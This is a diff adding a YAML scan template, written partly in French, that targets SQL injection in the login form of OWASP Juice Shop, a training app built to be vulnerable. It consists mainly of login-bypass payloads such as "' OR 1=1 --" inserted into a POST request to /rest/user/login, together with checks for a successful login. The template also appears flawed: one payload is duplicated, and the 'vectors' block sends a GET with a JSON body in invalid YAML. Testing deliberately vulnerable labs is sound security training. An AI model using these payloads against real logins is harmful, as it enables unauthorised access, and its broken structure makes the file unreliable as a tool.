@@ -1,0 +1,40 @@
+name: OWASP Juice Shop - Injection SQL dans formulaire de login
+type: vulnerability
+server:
+  protocol: http
+  host: <IP OU NOM DE DOMAIN>
+  path: /rest/user/login
+templates:
+  - |
+    {{ request }}
+    POST /rest/user/login HTTP/1.1
+    Host: {{ host }}
+    Content-Type: application/json
+    {
+      "username": "{{ payload }}",
+      "password": "{{ payload }}"
+    }
+
+    {{ response }}
+    Status code should be: 200
+    Response should contain: "Authentication successful"
+
+payload:
+  - "1' OR 1=1 --"
+  - "' OR 1=1 --"
+  - "1 OR 1=1 --"
+  - "1' OR 1=1 --"
+
+vectors:
+  - {{ request }}
+    GET /rest/user/login HTTP/1.1
+    Host: {{ host }}
+    Content-Type: application/json
+    {
+      "username": "{{ payload }}",
+      "password": "{{ payload }}"
+    }
+
+    {{ response }}
+    Status code should be: 200
+    Response should contain: "Authentication successful"
